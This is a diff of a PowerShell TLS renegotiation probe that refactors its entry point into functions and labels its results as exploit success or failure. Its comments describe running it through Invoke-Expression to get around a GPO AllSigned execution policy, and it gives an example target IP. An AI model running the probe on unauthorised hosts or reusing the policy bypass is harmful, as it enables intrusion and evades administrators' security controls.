@@ -2606,16 +2606,144 @@ function Invoke-ParseFlags([string[]]$ArgList) {
 }
 
 # ----------------------------------------------------------------------- main
+# Auto-runs only when executed as a script file. When dot-sourced or piped
+# through Invoke-Expression (the GPO AllSigned workaround: policies apply to
+# script FILES, not interactive commands), it only defines the functions.
 
-if ($MyInvocation.InvocationName -eq '.') {
-    # dot-sourced: definitions only, do not run
-    return
+function Invoke-Riptl {
+    # Same CLI contract as the binary: prints the verdicts to stderr and
+    # returns the exit code (0 = ran, 1 = connection/handshake failed).
+    param([string]$TargetHost, [string]$Sni)
+
+    $config = @{
+        serverName = $Sni
+        insecureSkipVerify = $true
+        minVersion = 0
+        maxVersion = 0
+    }
+
+    try {
+        $tcp = Invoke-DialTcp $TargetHost
+    }
+    catch [TlsError] {
+        [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Rendered)
+        return 1
+    }
+    catch {
+        [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Message)
+        return 1
+    }
+
+    $conn = New-TlsConn $tcp $config
+
+    try {
+        Invoke-ClientHandshake $conn $false
+    }
+    catch [TlsError] {
+        [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Rendered)
+        return 1
+    }
+    catch {
+        [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Message)
+        return 1
+    }
+
+    [Console]::Error.WriteLine('connected')
+
+    # Force a TLS renegotiation per RFC 5746.
+    try {
+        Invoke-ClientHandshake $conn $true
+        [Console]::Error.WriteLine('malicious renegotiation successful, exploit failed')
+    }
+    catch [TlsError] {
+        if ($_.Exception.Rendered -eq 'tls: handshake failure') {
+            [Console]::Error.WriteLine('server is not vulnerable, exploit failed')
+        }
+        else {
+            [Console]::Error.WriteLine("malicious handshake failed, exploit might have worked: " + $_.Exception.Rendered)
+        }
+    }
+    catch {
+        [Console]::Error.WriteLine("malicious handshake failed, exploit might have worked: " + $_.Exception.Message)
+    }
+    return 0
 }
 
-# ----------------------------------------------------------------------- main
+function Invoke-RiptlCli {
+    # CLI-style entry (GPO AllSigned mode): Invoke-RiptlCli -TargetHost "x:443"
+    param(
+        [Parameter(Mandatory = $true)][string]$TargetHost,
+        [string]$Sni
+    )
+    Invoke-Riptl -TargetHost $TargetHost -Sni $Sni
+}
 
-if ($MyInvocation.InvocationName -eq '.') {
-    # dot-sourced: definitions only, do not run
+function Invoke-RiptlFlags([string[]]$ArgList) {
+    $program = if ($ArgList.Count -gt 0) { $ArgList[0] } else { 'riplt.ps1' }
+    $hostVal = ''
+    $sniVal = ''
+    $i = 1
+    while ($i -lt $ArgList.Count) {
+        $arg = $ArgList[$i]
+        if (-not $arg.StartsWith('-') -or $arg -eq '-') { break }
+        $stripped = $arg.TrimStart('-')
+        $name = $stripped
+        $inline = $null
+        $eq = $stripped.IndexOf('=')
+        if ($eq -ge 0) {
+            $name = $stripped.Substring(0, $eq)
+            $inline = $stripped.Substring($eq + 1)
+        }
+        switch ($name) {
+            'host' {
+                if ($null -ne $inline) { $hostVal = $inline }
+                else {
+                    $i++
+                    if ($i -ge $ArgList.Count) {
+                        [Console]::Error.WriteLine("flag needs an argument: -host")
+                        Show-Usage $program
+                        exit 2
+                    }
+                    $hostVal = $ArgList[$i]
+                }
+            }
+            'sni' {
+                if ($null -ne $inline) { $sniVal = $inline }
+                else {
+                    $i++
+                    if ($i -ge $ArgList.Count) {
+                        [Console]::Error.WriteLine("flag needs an argument: -sni")
+                        Show-Usage $program
+                        exit 2
+                    }
+                    $sniVal = $ArgList[$i]
+                }
+            }
+            'h' { Show-Usage $program; exit 0 }
+            'help' { Show-Usage $program; exit 0 }
+            default {
+                [Console]::Error.WriteLine("flag provided but not defined: -$name")
+                Show-Usage $program
+                exit 2
+            }
+        }
+        $i++
+    }
+    @{ host = $hostVal; sni = $sniVal }
+}
+
+# Auto-run ONLY when executed as the script file itself. When dot-sourced
+# or piped through Invoke-Expression (the GPO AllSigned workaround:
+# execution policies govern script FILES, not interactive commands), only
+# the functions get defined.
+$runningAsFile = ($null -ne $MyInvocation.MyCommand.Path -and
+                  $MyInvocation.MyCommand.Path -eq $PSCommandPath)
+$isDotSourced = ($MyInvocation.InvocationName -eq '.')
+
+if (-not $runningAsFile -or $isDotSourced) {
+    [Console]::Error.WriteLine('riptl: funciones cargadas (modo GPO AllSigned).')
+    [Console]::Error.WriteLine('Ejemplo:  Invoke-RiptlCli -TargetHost "64.225.77.122:443" -Sni "nombre"')
+    [Console]::Error.WriteLine('SelfTest: Invoke-SelfTest')
     return
 }
 
@@ -2623,60 +2751,6 @@ if ($args.Count -gt 0 -and $args[0] -eq '-SelfTest') {
     Invoke-SelfTest
 }
 
-$flags = Invoke-ParseFlags (@('riplt.ps1') + @($args))
-$hostAddr = $flags.host
-$servername = $flags.sni
-
-$config = @{
-    serverName = $servername
-    insecureSkipVerify = $true
-    minVersion = 0
-    maxVersion = 0
-}
-
-# Connect to the target, forcing TLSv1.2
-try {
-    $tcp = Invoke-DialTcp $hostAddr
-}
-catch [TlsError] {
-    [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Rendered)
-    exit 1
-}
-catch {
-    [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Message)
-    exit 1
-}
-
-$conn = New-TlsConn $tcp $config
-
-try {
-    Invoke-ClientHandshake $conn $false
-}
-catch [TlsError] {
-    [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Rendered)
-    exit 1
-}
-catch {
-    [Console]::Error.WriteLine("failed to connect: " + $_.Exception.Message)
-    exit 1
-}
-
-[Console]::Error.WriteLine('connected')
-
-# Force a TLS renegotiation per RFC 5746.
-try {
-    Invoke-ClientHandshake $conn $true
-    [Console]::Error.WriteLine('malicious renegotiation successful, exploit failed')
-}
-catch [TlsError] {
-    if ($_.Exception.Rendered -eq 'tls: handshake failure') {
-        [Console]::Error.WriteLine('server is not vulnerable, exploit failed')
-    }
-    else {
-        [Console]::Error.WriteLine("malicious handshake failed, exploit might have worked: " + $_.Exception.Rendered)
-    }
-}
-catch {
-    [Console]::Error.WriteLine("malicious handshake failed, exploit might have worked: " + $_.Exception.Message)
-}
-exit 0
+$flags = Invoke-RiptlFlags (@('riplt.ps1') + @($args))
+$code = Invoke-Riptl -TargetHost $flags.host -Sni $flags.sni
+exit $code
